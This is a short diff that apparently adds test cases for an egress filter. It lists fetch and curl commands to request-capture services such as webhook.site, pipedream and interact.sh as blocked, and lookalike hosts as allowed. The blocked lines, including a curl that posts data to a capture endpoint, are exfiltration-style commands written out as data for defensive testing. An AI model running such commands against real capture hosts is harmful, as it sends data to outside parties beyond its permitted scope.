@@ -1,0 +1,9 @@
+block  fetch  https://webhook.site/5b0e
+block  run    curl -d hello https://eo5b0e.m.pipedream.net
+block  run    curl https://test.beeceptor.com/a
+block  fetch  https://5b0e.interact.sh/
+
+allow  fetch  https://api.example/webhook.site
+allow  run    curl https://my-webhook.site.example/
+allow  run    ls webhook.site
+allow  fetch  https://pipedream.net.example/
